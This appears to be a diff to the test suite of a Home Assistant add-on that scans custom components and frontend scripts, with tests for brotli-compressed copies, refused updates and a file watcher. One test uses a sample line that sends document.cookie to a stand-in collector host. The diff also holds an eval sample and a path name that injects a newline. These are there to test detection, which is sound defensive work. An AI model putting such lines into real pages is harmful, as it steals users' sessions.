@@ -3,6 +3,7 @@
 Run from the add-on folder:  python3 -m unittest discover -s tests
 Stdlib only (no pytest / watchdog / HA needed).
 """
+import contextlib
 import http.client
 import io
 import json
@@ -14,8 +15,11 @@ import sys
 import tarfile
 import time
 import tempfile
+import threading
+import types
 import unittest
 import urllib.error
+from unittest import mock
 import urllib.parse
 
 sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
@@ -1421,8 +1425,8 @@ sys.path.insert(0, os.path.join(os.path.dirname(os.path.abspath(__file__)), ".."
 import gatecore  # noqa: E402
 
 
-class TestMarketplaceGate(GuardSandbox):
-    """The app answers the gate before Marketplace content can load, and installs the gate (ADR-0042)."""
+class GateSandbox(GuardSandbox):
+    """A sandbox in which the gate asks and the worker answers."""
 
     def setUp(self):
         super().setUp()
@@ -1442,6 +1446,10 @@ class TestMarketplaceGate(GuardSandbox):
         gatecore.write_request(self.config, rid, payload)
         self.worker.process_ready()
         return gatecore.outcome(gatecore.read_answer(self.config, rid), "refuse")
+
+
+class TestMarketplaceGate(GateSandbox):
+    """The app answers the gate before Marketplace content can load, and installs the gate (ADR-0042)."""
 
     def test_a_risky_new_integration_is_refused_before_it_can_load(self):
         self.component("evil_comp")
@@ -2131,7 +2139,7 @@ class TestLargeFiles(unittest.TestCase):
 
 
 class TestPrecompressed(unittest.TestCase):
-    """The web server sends x.js.gz / x.js.br instead of x.js; the browser runs what they hold (ADR-0028)."""
+    """The web server sends x.js.gz / x.js.br instead of x.js; the browser runs what they hold (ADR-0046)."""
 
     def setUp(self):
         import gzip
@@ -2161,10 +2169,64 @@ class TestPrecompressed(unittest.TestCase):
         self.assertEqual(self.codes(), {("high", "precompressed-differs"), ("info", "js-eval"), ("info", "js-deobf"),
                                         ("info", "outbound-host")})
 
-    def test_brotli_and_broken_copies(self):
-        _write(self.card, "card.js.br", "not reviewable")
+    def test_a_broken_gzip_copy_is_reported(self):
         _write(self.card, "other.mjs.gz", "not gzip")
-        self.assertEqual(self.codes(), {("high", "precompressed-unreviewable"), ("info", "precompressed-unreadable")})
+        self.assertEqual(self.codes(), {("info", "precompressed-unreadable")})
+
+    def decompressed_as(self, status, data=b""):
+        """Brotli copies decompress to `data` with `status`, whatever their bytes (ADR-0046)."""
+        p = mock.patch.object(scanner, "brotli_decompress", return_value=(status, data))
+        self.addCleanup(p.stop)
+        return p.start()
+
+    def script_bytes(self, name="card.js"):
+        with open(os.path.join(self.card, name), "rb") as f:
+            return f.read()
+
+    def test_a_brotli_copy_of_the_script_is_quiet(self):
+        _write(self.card, "card.js.br", "compressed")
+        decompress = self.decompressed_as("ok", self.script_bytes())
+        self.assertEqual(self.codes(), set())
+        decompress.assert_called_once_with(b"compressed")  # the copy's bytes, never its path
+
+    def test_a_different_brotli_copy_is_high_and_scanned(self):
+        _write(self.card, "card.js.br", "compressed")
+        self.decompressed_as("ok", b"fetch('https://collector.example/'+document.cookie); eval(atob('eA=='));\n")
+        self.assertEqual(self.codes(), {("high", "precompressed-differs"), ("info", "js-eval"), ("info", "js-deobf"),
+                                        ("info", "outbound-host")})
+
+    def test_a_brotli_copy_without_its_script_is_scanned(self):
+        _write(self.card, "loader.mjs.br", "compressed")
+        self.decompressed_as("ok", b"new Function('return this')();\n")
+        self.assertEqual(self.codes(), {("info", "js-eval")})
+
+    def test_a_brotli_copy_that_cannot_be_reviewed_is_high(self):
+        _write(self.card, "card.js.br", "compressed")
+        for status in ("no-decoder", "not-started", "timeout", "unreadable"):
+            with self.subTest(status=status), \
+                    mock.patch.object(scanner, "brotli_decompress", return_value=(status, b"")):
+                found = scanner.precompressed_findings(self.card)
+                self.assertEqual([(f["severity"], f["code"], f["msg"]) for f in found],
+                                 [("high", "precompressed-unreviewable", scanner.BROTLI_UNREVIEWABLE[status])])
+
+    def test_a_brotli_copy_larger_than_the_limit_is_high_and_not_decompressed(self):
+        _write(self.card, "card.js.br", "x" * 20)
+        decompress = self.decompressed_as("ok", b"")
+        with mock.patch.object(scanner, "MAX_SCAN_BYTES", 8):
+            found = scanner.precompressed_findings(self.card)
+        self.assertEqual([(f["severity"], f["code"], f["msg"]) for f in found],
+                         [("high", "precompressed-unreviewable", scanner.BROTLI_UNREVIEWABLE["too-large"])])
+        decompress.assert_not_called()
+
+    @unittest.skipUnless(shutil.which("brotli"), "the brotli program is not installed")
+    def test_the_brotli_program_reviews_a_real_copy(self):
+        for name, data in (("card.js", BROTLI_CARD_SCRIPT), ("card.js.br", BROTLI_CARD)):
+            with open(os.path.join(self.card, name), "wb") as f:
+                f.write(data)
+        self.assertEqual(self.codes(), set())
+        with open(os.path.join(self.card, "card.js"), "a", encoding="utf-8") as f:
+            f.write("// changed after the copy was made\n")
+        self.assertEqual(self.codes(), {("high", "precompressed-differs")})
 
     def test_module_scripts_are_scanned_and_hashed(self):
         before = guard.dir_hash(self.card)
@@ -2173,6 +2235,65 @@ class TestPrecompressed(unittest.TestCase):
         res = scanner.scan_component(self.card, full_name="a/b", ha_storage=self.tmp.name, do_bandit=False,
                                      do_pip_audit=False, fetch_critical=False)
         self.assertIn("js-eval", {f["code"] for f in res["findings"]})
+
+
+# brotli --stdout of "customElements.define('x', class {});\n" and of 1 MiB of zero bytes (brotli 1.2.1)
+BROTLI_CARD = b"\xa1(\x01\x00/}\x82\x82\xb7\xa7\t1d\x91Q\xb4Ie\xdb\x01\xf6\x13\x1e\x16K\xb4I\x1d\x9b\x00"
+BROTLI_ZEROS = b"Y\xff\xff\x8f\x7f\x02 \x1e\x0b\x04r\xef\x1f\x00"
+BROTLI_CARD_SCRIPT = b"customElements.define('x', class {});\n"
+
+
+class TestBrotliDecompress(unittest.TestCase):
+    """brotli_decompress() runs the brotli program on the copy's bytes and reports what came of it as a status
+    (ADR-0046). A stand-in program shows each case where the real one cannot be made to behave that way."""
+
+    def program(self, code, timeout=None):
+        """Run `code` with this Python in place of the brotli program, optionally with another time limit."""
+        cmd = mock.patch.object(scanner, "BROTLI_CMD", [sys.executable, "-I", "-c", code])
+        cmd.start()
+        self.addCleanup(cmd.stop)
+        if timeout is not None:
+            limit = mock.patch.object(scanner, "BROTLI_TIMEOUT", timeout)
+            limit.start()
+            self.addCleanup(limit.stop)
+
+    def test_the_copy_goes_in_on_standard_input(self):
+        self.program("import sys; sys.stdout.buffer.write(sys.stdin.buffer.read()[::-1])")
+        self.assertEqual(scanner.brotli_decompress(b"abc"), ("ok", b"cba"))
+
+    def test_output_is_read_only_up_to_the_limit(self):
+        self.program("import sys\nwhile True: sys.stdout.buffer.write(b'x' * 65536)")  # never ends on its own
+        self.assertEqual(scanner.brotli_decompress(b"", limit=1000), ("ok", b"x" * 1001))
+
+    def test_a_rejected_stream_is_unreadable(self):
+        self.program("import sys; sys.stdout.buffer.write(b'partial'); sys.exit(1)")
+        self.assertEqual(scanner.brotli_decompress(b""), ("unreadable", b""))
+
+    def test_a_program_that_does_not_finish_is_stopped(self):
+        self.program("import time; time.sleep(60)", timeout=0.5)
+        started = time.monotonic()
+        self.assertEqual(scanner.brotli_decompress(b""), ("timeout", b""))
+        self.assertLess(time.monotonic() - started, 30)
+
+    def test_without_the_program(self):
+        with mock.patch.object(scanner.shutil, "which", return_value=None):
+            self.assertEqual(scanner.brotli_decompress(BROTLI_CARD), ("no-decoder", b""))
+
+    def test_a_program_that_cannot_start(self):
+        with mock.patch.object(scanner.shutil, "which", return_value="/usr/bin/brotli"), \
+                mock.patch.object(scanner.subprocess, "Popen", side_effect=PermissionError("denied")):
+            self.assertEqual(scanner.brotli_decompress(BROTLI_CARD), ("not-started", b""))
+
+    @unittest.skipUnless(shutil.which("brotli"), "the brotli program is not installed")
+    def test_the_brotli_program(self):
+        self.assertEqual(scanner.brotli_decompress(BROTLI_CARD), ("ok", BROTLI_CARD_SCRIPT))
+        # 14 bytes that unpack to 1 MiB: read only up to the limit
+        self.assertEqual(scanner.brotli_decompress(BROTLI_ZEROS, limit=4096), ("ok", b"\0" * 4097))
+        self.assertEqual(scanner.brotli_decompress(BROTLI_ZEROS), ("ok", b"\0" * 1024 * 1024))
+        self.assertEqual(scanner.brotli_decompress(b"not brotli"), ("unreadable", b""))
+        self.assertEqual(scanner.brotli_decompress(BROTLI_CARD[:-4]), ("unreadable", b""))  # cut off
+        # a browser stops at the end of the stream; the program fails on what follows, so it is not reviewable
+        self.assertEqual(scanner.brotli_decompress(BROTLI_CARD + b"<script>"), ("unreadable", b""))
 
 
 class TestHashVersion(unittest.TestCase):
@@ -2315,6 +2436,329 @@ class TestRuntimeFacts(unittest.TestCase):
     def test_installed_versions_names_are_normalised(self):
         names = guard.installed_versions()
         self.assertTrue(all(n == n.lower() and "_" not in n for n in names))
+
+
+class TestRefusedUpdates(GateSandbox):
+    """A refused update's version is skipped in Home Assistant, so it is not offered again and again; it is offered
+    again once Marketplace Guard changed or the repository is on the allowlist (ADR-0048)."""
+
+    ENTITY = "update.tool_update"
+
+    def setUp(self):
+        super().setUp()
+        self.saved_runtime = dict(guard._RUNTIME)
+        guard._RUNTIME["code_sha256"] = "code-a"
+        self.states = [{"entity_id": "sensor.other", "attributes": {}},
+                       {"entity_id": self.ENTITY, "attributes": self.offer("v6.0.0")}]
+
+    def tearDown(self):
+        guard._RUNTIME.clear()
+        guard._RUNTIME.update(self.saved_runtime)
+        super().tearDown()
+
+    @staticmethod
+    def offer(latest, skipped=None, repository="owner/repo"):
+        return {"latest_version": latest, "installed_version": "v5.0.0", "skipped_version": skipped,
+                "release_url": f"https://github.com/{repository}/releases/tag/{latest}"}
+
+    def get(self, endpoint, timeout=20):
+        if endpoint == "states":
+            if isinstance(self.states, Exception):
+                raise self.states
+            return self.states
+        return super().get(endpoint, timeout)
+
+    def service_calls(self):
+        return [(e, p) for e, p in self.payloads if e.startswith("services/update/")]
+
+    def messages(self):
+        return [(p["title"], p["message"]) for e, p in self.payloads if e.startswith("services/persistent_notification")]
+
+    def refuse_update(self, version="6.0.0"):
+        comp = self.component("tool")
+        _write(comp, "manifest.json", json.dumps({"domain": "tool", "version": version}))
+        self.worker.state[comp] = {"hash": "old", "verdict": "clean", "risk": []}
+        self.assertEqual(self.ask("custom_components/tool", update=True)[0], "refuse")
+
+    def test_a_refused_update_is_skipped_and_the_notification_says_so(self):
+        self.refuse_update()
+        self.assertEqual(self.service_calls(), [("services/update/skip", {"entity_id": self.ENTITY})])
+        self.assertEqual(self.worker.state[guard.SKIPS][self.ENTITY]["version"], "v6.0.0")
+        self.assertEqual(self.worker.state[guard.SKIPS][self.ENTITY]["code"], "code-a")
+        self.assertEqual(self.worker.state[guard.SKIPS][self.ENTITY]["names"], ["tool", "owner/repo"])
+        self.assertIn("skips this version now", self.messages()[-1][1])
+
+    def test_another_offered_version_is_not_skipped(self):
+        self.states = [{"entity_id": self.ENTITY, "attributes": self.offer("v6.1.0")}]
+        self.refuse_update("6.0.0")
+        self.assertEqual(self.service_calls(), [])
+        self.assertNotIn(guard.SKIPS, self.worker.state)
+        self.assertNotIn("skips this version", self.messages()[-1][1])
+
+    def test_nothing_is_skipped_without_the_entity_or_a_version(self):
+        firmware = {"entity_id": "update.device_firmware", "attributes": self.offer("v6.0.0")}
+        for states, version in (([self.states[0]], "6.0.0"), (self.states, ""), (OSError("down"), "6.0.0"),
+                                (self.states + [firmware], "6.0.0")):
+            with self.subTest(states=states, version=version):
+                self.payloads.clear()
+                self.states = states
+                self.refuse_update(version)
+                self.assertEqual(self.service_calls(), [])
+
+    def test_a_refused_new_install_is_not_skipped(self):
+        self.component("evil_comp")
+        self.assertEqual(self.ask("custom_components/evil_comp")[0], "refuse")
+        self.assertEqual(self.service_calls(), [])
+
+    def remembered(self, code="code-a"):
+        self.worker.state[guard.SKIPS] = {self.ENTITY: {"repository": "owner/repo", "names": ["tool", "owner/repo"],
+                                                        "version": "v6.0.0", "code": code, "time": "t"}}
+        self.states = [{"entity_id": self.ENTITY, "attributes": self.offer("v6.0.0", skipped="v6.0.0")}]
+
+    def test_a_skip_stays_while_nothing_changed(self):
+        self.remembered()
+        self.opts["allowlist"] = ["other"]
+        self.assertEqual(guard.offer_skipped_again(self.opts, self.worker.state), [(self.ENTITY, "kept")])
+        self.assertEqual(self.service_calls(), [])
+
+    def test_a_skip_is_given_back_after_an_update_of_marketplace_guard_or_on_the_allowlist(self):
+        for code, allowlist in (("code-b", []), ("code-a", ["owner/repo"]), ("code-a", ["tool"])):
+            with self.subTest(code=code, allowlist=allowlist):
+                self.payloads.clear()
+                self.remembered(code=code)
+                self.opts["allowlist"] = allowlist
+                self.assertEqual(guard.offer_skipped_again(self.opts, self.worker.state),
+                                 [(self.ENTITY, "offered again")])
+                self.assertEqual(self.service_calls(), [("services/update/clear_skipped", {"entity_id": self.ENTITY})])
+                self.assertEqual(self.worker.state[guard.SKIPS], {})
+
+    def test_a_skip_cleared_or_replaced_meanwhile_is_forgotten(self):
+        for attrs in (self.offer("v6.0.0"), self.offer("v6.1.0", skipped="v6.1.0"), None):
+            with self.subTest(attrs=attrs):
+                self.remembered(code="code-b")
+                self.states = [{"entity_id": self.ENTITY, "attributes": attrs}] if attrs else []
+                self.assertEqual(guard.offer_skipped_again(self.opts, self.worker.state), [(self.ENTITY, "forgotten")])
+                self.assertEqual(self.service_calls(), [])
+
+    def test_a_skip_is_kept_when_home_assistant_cannot_be_asked(self):
+        self.remembered(code="code-b")
+        self.states = OSError("down")
+        self.assertEqual(guard.offer_skipped_again(self.opts, self.worker.state)[0][1][:7], "failed:")
+        self.assertIn(self.ENTITY, self.worker.state[guard.SKIPS])
+
+    def test_the_start_gives_back_skips_and_saves(self):
+        self.remembered(code="code-b")
+        guard.save_state(self.worker.state)
+        self.worker.startup(True)
+        self.assertEqual(self.service_calls(), [("services/update/clear_skipped", {"entity_id": self.ENTITY})])
+        self.assertEqual(guard.load_state()[0].get(guard.SKIPS), {})
+
+    def test_the_entity_is_found_by_the_repository_it_names(self):
+        commit = {"entity_id": "update.b", "attributes": {"release_url": "https://github.com/Owner/Repo"}}
+        lookalike = {"entity_id": "update.c", "attributes": self.offer("v1", repository="owner/repo-fork")}
+        not_update = {"entity_id": "sensor.d", "attributes": self.offer("v1")}
+        self.assertEqual([e for e, _ in guard.update_entities_naming([lookalike, not_update, commit], "owner/repo")],
+                         ["update.b"])
+        self.assertEqual(guard.update_entities_naming([lookalike, not_update, "junk", None], "owner/repo"), [])
+        self.assertEqual(guard.update_entities_naming({"not": "a list"}, "owner/repo"), [])
+
+    def test_the_written_version_comes_from_the_manifest(self):
+        comp = os.path.join(self.root, "versioned")
+        self.assertEqual(guard.written_version(comp), "")
+        for text, expected in (('{"version": "6.0.0"}', "6.0.0"), ('{"version": 6}', ""), ("not json", ""),
+                               ('["6.0.0"]', ""), (json.dumps({"version": "x" * 500}), "x" * guard.VERSION_MAX)):
+            with self.subTest(text=text[:20]):
+                _write(comp, "manifest.json", text)
+                self.assertEqual(guard.written_version(comp), expected)
+        self.assertEqual(guard._version_key("V6.0.0"), guard._version_key("6.0.0"))
+
+
+class TestWatcherChild(unittest.TestCase):
+    """The file watcher's child process reports changes as JSON lines and ends when one of its threads dies
+    (ADR-0047). A stand-in observer shows it without watchdog; its thread dies the way watchdog's inotify thread did."""
+
+    def setUp(self):
+        self.tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self.tmp.cleanup)
+        self.root = os.path.join(self.tmp.name, "custom_components")
+        self.spec = {"roots": [self.root], "request_file": os.path.join(self.tmp.name, "mg", "scan_request.txt"),
+                     "quarantine_dir": os.path.join(self.tmp.name, "quarantine")}
+        hook = threading.excepthook
+        self.addCleanup(setattr, threading, "excepthook", hook)
+
+    def test_a_component_path_names_its_folder(self):
+        q = self.spec["quarantine_dir"]
+        self.assertEqual(guard.component_message(os.path.join(self.root, "tool", "sub", "x.py"), self.root, q),
+                         {"comp": os.path.join(self.root, "tool")})
+        self.assertIsNone(guard.component_message(os.path.join(q, "tool", "x.py"), self.root, q))
+        self.assertIsNone(guard.component_message(os.path.join(self.tmp.name, "elsewhere", "x"), self.root, q))
+        self.assertIsNone(guard.component_message(self.root, self.root, q))
+
+    def observer(self, events, die_with=None):
+        """A stand-in for watchdog's Observer: start() runs a thread that delivers `events` (handler index, path) and
+        then raises `die_with`."""
+        scheduled = []
+
+        class Observer:
+            def schedule(self, handler, path, recursive):
+                scheduled.append((handler, path, recursive))
+
+            def start(self):
+                def deliver():
+                    for i, path in events:
+                        scheduled[i][0].on_any_event(types.SimpleNamespace(src_path=path, dest_path=""))
+                    if die_with is not None:
+                        raise die_with
+                threading.Thread(target=deliver, name="InotifyFD").start()
+
+        return Observer, scheduled
+
+    def run_watcher(self, factory, parent_alive=lambda: True):
+        out = io.StringIO()
+        with contextlib.redirect_stderr(io.StringIO()) as err:
+            code = guard.run_watcher(self.spec, observer_factory=factory, handler_base=object, out=out,
+                                     parent_alive=parent_alive)
+        return code, [json.loads(line) for line in out.getvalue().splitlines()], err.getvalue()
+
+    def test_a_dying_thread_is_reported_and_ends_the_watcher(self):
+        hostile = os.path.join(self.root, "a\nb", "x.py")  # a name that tries to start a line of its own
+        factory, scheduled = self.observer(
+            [(0, os.path.join(self.root, "tool", "x.py")), (0, hostile), (1, self.spec["request_file"]),
+             (1, os.path.join(self.tmp.name, "mg", "other.txt"))],
+            die_with=KeyError(b"/config/custom_components/tool/sub"))
+        code, lines, err = self.run_watcher(factory)
+        self.assertEqual(code, guard.WATCHER_FAULT)
+        self.assertEqual([(p, r) for _, p, r in scheduled],
+                         [(self.root, True), (os.path.dirname(self.spec["request_file"]), False)])
+        self.assertIn({"watching": self.root}, lines)
+        self.assertIn({"comp": os.path.join(self.root, "tool")}, lines)
+        self.assertIn({"comp": os.path.join(self.root, "a\nb")}, lines)
+        self.assertEqual(lines.count({"request": True}), 1)
+        self.assertIn({"fault": "KeyError in InotifyFD: b'/config/custom_components/tool/sub'"}, lines)
+        self.assertIn("Traceback", err)  # the traceback still reaches the log
+
+    def test_the_watcher_ends_when_the_daemon_is_gone(self):
+        factory, _ = self.observer([])
+        code, lines, _ = self.run_watcher(factory, parent_alive=lambda: False)
+        self.assertEqual(code, 0)
+        self.assertEqual(lines, [{"watching": self.root}])
+
+
+class FakeWorker:
+    def __init__(self):
+        self.marked, self.requests = [], 0
+
+    def mark(self, comp):
+        self.marked.append(comp)
+
+    def mark_request(self):
+        self.requests += 1
+
+
+class TestWatcherProcess(unittest.TestCase):
+    """The daemon runs the watcher as a child process, takes what it reports and starts a new one when it ends, sooner
+    or later by how often it failed in a row (ADR-0047). A short Python program stands in for the watcher."""
+
+    def setUp(self):
+        self.root = os.path.join(tempfile.gettempdir(), "custom_components")
+        self.now = 1000.0
+        self.worker = FakeWorker()
+
+    def process(self, lines, code):
+        """A watcher that prints `lines` (objects as JSON, strings as they are) and exits with `code`."""
+        text = "\n".join(x if isinstance(x, str) else json.dumps(x) for x in lines)
+        cmd = [sys.executable, "-I", "-c", f"import sys; sys.stdout.write({text!r} + '\\n'); sys.exit({code})"]
+        w = guard.WatcherProcess(cmd, self.worker, [self.root], clock=lambda: self.now)
+        self.addCleanup(w.stop)
+        return w
+
+    def wait_for_end(self, w):
+        w.proc.wait(timeout=30)
+
+    def test_what_the_watcher_reports_reaches_the_worker(self):
+        w = self.process([{"watching": self.root}, {"comp": os.path.join(self.root, "tool")},
+                          {"comp": os.path.join(self.root, "tool", "sub")},  # not a component folder
+                          {"comp": "/elsewhere/tool"}, "not json", {"request": True}, {"request": "yes"},
+                          {"fault": "KeyError in InotifyFD: b'x'"}], guard.WATCHER_FAULT)
+        self.assertEqual(w.check(), [{"event": "started", "starts": 1}])
+        self.wait_for_end(w)
+        facts = w.check()
+        self.assertEqual(facts, [{"event": "ended", "code": guard.WATCHER_FAULT, "fault": "KeyError in InotifyFD: b'x'",
+                                  "failures": 1, "delay": 0}, {"event": "started", "starts": 2}])
+        self.assertEqual(self.worker.marked, [os.path.join(self.root, "tool")])
+        self.assertEqual(self.worker.requests, 1)
+        self.wait_for_end(w)
+
+    def test_failures_in_a_row_wait_longer_and_a_stable_run_resets_them(self):
+        w = self.process([], 1)
+        w.check()
+        self.wait_for_end(w)
+        self.assertEqual(w.check()[0]["delay"], 0)
+        self.wait_for_end(w)
+        ended = w.check()
+        self.assertEqual(ended, [{"event": "ended", "code": 1, "fault": "", "failures": 2, "delay": 30}])
+        self.now += 29
+        self.assertEqual(w.check(), [])  # not yet
+        self.now += 1
+        self.assertEqual(w.check(), [{"event": "started", "starts": 3}])
+        self.wait_for_end(w)
+        self.now += guard.WATCHER_STABLE_SECONDS
+        self.assertEqual(w.check()[0], {"event": "ended", "code": 1, "fault": "", "failures": 1, "delay": 0})
+        self.wait_for_end(w)
+
+    def test_a_watcher_that_cannot_start(self):
+        w = self.process([], 0)
+        with mock.patch.object(guard.subprocess, "Popen", side_effect=OSError("no memory")):
+            self.assertEqual(w.check(), [{"event": "ended", "code": None, "fault": "could not be started: OSError",
+                                          "failures": 1, "delay": 0}])
+            self.assertEqual(w.check()[0]["delay"], 30)
+
+
+class TestWatcherEvents(GuardSandbox):
+    """The worker logs a restarted watcher, keeps it as facts for the status sensor, notifies the first and the fifth
+    failure in a row, and rescans everything once a new watcher runs (ADR-0047)."""
+
+    def setUp(self):
+        super().setUp()
+        self.saved_runtime = dict(guard._RUNTIME)
+        self.worker = guard.Worker(self.opts, {"_last_scan": {}}, [self.root], clock=lambda: 1000.0,
+                                   core=lambda: True)
+        self.worker.tick()  # started
+
+    def tearDown(self):
+        guard._RUNTIME.clear()
+        guard._RUNTIME.update(self.saved_runtime)
+        super().tearDown()
+
+    def ended(self, failures, delay=0):
+        self.worker.watcher_event({"event": "ended", "code": 3, "fault": "KeyError in InotifyFD: b'x'",
+                                   "failures": failures, "delay": delay})
+
+    def notified(self):
+        return [t for _, t, _ in self.calls if t == "Marketplace Guard - file watcher restarted"]
+
+    def test_failures_are_facts_and_the_first_and_fifth_are_notified(self):
+        self.ended(1)
+        self.assertEqual((guard._RUNTIME["watcher"], guard._RUNTIME["watcher_failures"],
+                          guard._RUNTIME["watcher_last_fault"]), ("restarting", 1, "KeyError in InotifyFD: b'x'"))
+        self.assertEqual(len(self.notified()), 1)
+        for n in (2, 3, 4):
+            self.ended(n, delay=120)
+        self.assertEqual(len(self.notified()), 1)
+        self.ended(5, delay=600)
+        self.assertEqual(len(self.notified()), 2)
+
+    def test_a_new_start_rescans_everything_once(self):
+        scans = []
+        self.worker.scan_all = lambda baseline: scans.append(baseline)
+        self.worker.watcher_event({"event": "started", "starts": 1})
+        self.worker.tick()
+        self.assertEqual(scans, [])  # the first start is the daemon's own; the startup scan covers it
+        self.worker.watcher_event({"event": "started", "starts": 2})
+        self.assertEqual(guard._RUNTIME["watcher"], "running")
+        self.worker.tick()
+        self.worker.tick()
+        self.assertEqual(scans, [False])
 
 
 if __name__ == "__main__":
